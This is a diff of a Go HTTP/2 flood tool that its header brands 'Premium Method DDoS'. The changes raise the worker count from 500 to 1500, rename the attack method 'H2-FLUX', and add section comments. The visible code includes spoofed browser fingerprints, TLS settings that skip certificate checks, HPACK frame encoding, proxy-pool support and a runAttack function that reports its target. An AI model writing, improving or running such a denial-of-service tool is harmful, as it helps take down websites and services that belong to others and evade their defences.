@@ -1,5 +1,8 @@
-package main
+// Create by : © ytdizflyze
+// Premium Method DDoS
 
+// >> = // = [ Import ] = // = >> //
+package main
 import (
 	"bufio"
 	"bytes"
@@ -24,6 +27,7 @@ import (
 	"time"
 )
 
+// >> = // = [ Warna ] = // = >> //
 const (
 	HAPUS          = "\033[0m"
 	MERAH          = "\033[31m"
@@ -36,8 +40,9 @@ const (
 	MASA_DEPAN_NYA = "\033[97m"
 )
 
+// >> = // = [ Configurasi ] = // = >> //
 const (
-	Workers     = 500
+	Workers     = 1500
 	BatchSize   = 20
 	MaxStreamID = 1<<31 - 1
 	DialTimeout = 2 * time.Second
@@ -102,6 +107,7 @@ type BPF struct {
 	DNT         string
 }
 
+// >> = // = [ Browser ] = // = >> //
 var PFS = []BPF{
 	{
 		UA:          "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/144.0.0.0 Safari/537.36",
@@ -238,6 +244,7 @@ type HpackEncoder struct {
 	maxSize int
 }
 
+// >> = // = [ Hpack Frame ] = // = >> //
 func NewHpackEncoder() *HpackEncoder {
 	return &HpackEncoder{
 		static: [][2]string{
@@ -745,13 +752,16 @@ func dialTLS(ctx context.Context, host string, alpn []string, proxy *url.URL) (*
 
 	disarm := closeOnCancel(ctx, raw)
 	defer disarm()
-
+	
+	// >> = // = [ Tls ] = // = >> //
 	cfg := &tls.Config{
 		InsecureSkipVerify: true,
 		ServerName:         host,
 		MinVersion:         tls.VersionTLS12,
 		MaxVersion:         tls.VersionTLS13,
 		NextProtos:         alpn,
+		
+		// >> = // = [ Tls Cyper ] = // = >> //
 		CipherSuites: []uint16{
 			tls.TLS_AES_128_GCM_SHA256,
 			tls.TLS_AES_256_GCM_SHA384,
@@ -1825,15 +1835,14 @@ func runAttack(tgt string, dur int, cookie string) {
 	printInfo("Author", "Diz Flyze Ofc              ", "True")
 	printInfo("Target", host, "")
 	printInfo("Port  ", "443                        ", "True")
-	printInfo("Method", "GET (H2 raw+HPACK lite)   ", "True")
-	printInfo("Mode  ", "LOW-LEVEL H2+concurrent   ", "True")
+	printInfo("Method", "H2-FLUX                    ", "True")
 	printInfo("Worker", fmt.Sprintf("%d                       ", Workers), "True")
-	printInfo("Batch ", fmt.Sprintf("%d                        ", BatchSize), "True")
+	printInfo("Batch ", fmt.Sprintf("%d                         ", BatchSize), "True")
 	if len(proxyPool) > 0 {
 		printInfo("Proxy ", fmt.Sprintf("%-27d", len(proxyPool)), "True")
 		printInfo("P-Type", fmt.Sprintf("%-27s", defaultProxyScheme), "True")
 	} else {
-		printInfo("Proxy ", "DIRECT (no proxy.txt)      ", "")
+		printInfo("Proxy ", "DIRECT             ", "")
 	}
 	printInfo("HTTP  ", fmt.Sprintf("%-24s   ", cfg.HTTPVersion), "True")
 	if cookie != "" {
